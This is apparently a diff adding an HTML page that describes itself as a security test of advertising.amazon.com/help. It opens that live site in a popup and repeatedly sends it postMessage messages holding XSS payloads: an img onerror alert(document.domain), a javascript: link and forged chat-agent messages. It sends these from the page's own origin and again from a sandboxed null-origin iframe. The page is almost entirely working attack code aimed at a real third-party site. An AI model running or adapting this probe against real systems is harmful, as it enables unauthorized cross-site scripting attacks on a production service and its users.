@@ -1,0 +1,23 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>HMH postMessage test</title>
+<h3>Security test: sends made-up marker messages to advertising.amazon.com/help. Collects nothing.</h3>
+<button id="b" style="width:300px;height:60px">Open from this origin</button>
+<p id="s">idle</p>
+<iframe id="f" sandbox="allow-scripts allow-popups allow-popups-to-escape-sandbox" width="500" height="160"></iframe>
+<script>
+function battery(tag){
+  var h='<span class="HelpTip" helptiptype="hoops" helptiptext="'+tag+'<a href=javascript:alert(document.domain)>x</a>">'+tag+'</span><img src=x onerror=alert(document.domain)>';
+  return [h,{type:'message',content:h,html:h},{type:'HelpTip',helptiptext:h,helptiptype:'hoops'},{action:'openContactUs',payload:{content:h,message:h}},{type:'contact-us',data:h},{eventName:'hmh',detail:{html:h,text:h}},JSON.stringify({type:'message',content:h,html:h}),JSON.stringify({topic:'aws/chat',content:JSON.stringify({Content:h,ContentType:'text/plain',ParticipantRole:'AGENT',Type:'MESSAGE'})})];
+}
+function run(tag,say){
+  var w=window.open('https://advertising.amazon.com/help','_blank');
+  if(!w){say('popup blocked');return}
+  var n=0,sent=0,t=setInterval(function(){
+    battery(tag).forEach(function(m){try{w.postMessage(m,'*');sent++}catch(e){}});
+    say(tag+' origin='+self.origin+' rounds='+(++n)+' sent='+sent+' closed='+w.closed);
+    if(n>=15)clearInterval(t);
+  },2000);
+}
+document.getElementById('b').onclick=function(){run('zqXO',function(x){document.getElementById('s').textContent=x})};
+document.getElementById('f').srcdoc='<button id=b style="width:300px;height:60px">Open from null origin</button><p id=s>idle</p><script>'+battery.toString().replace(/<\//g,'<\\/')+run.toString()+';document.getElementById("b").onclick=function(){run("zqNO",function(x){document.getElementById("s").textContent=x})}<\/script>';
+</script>
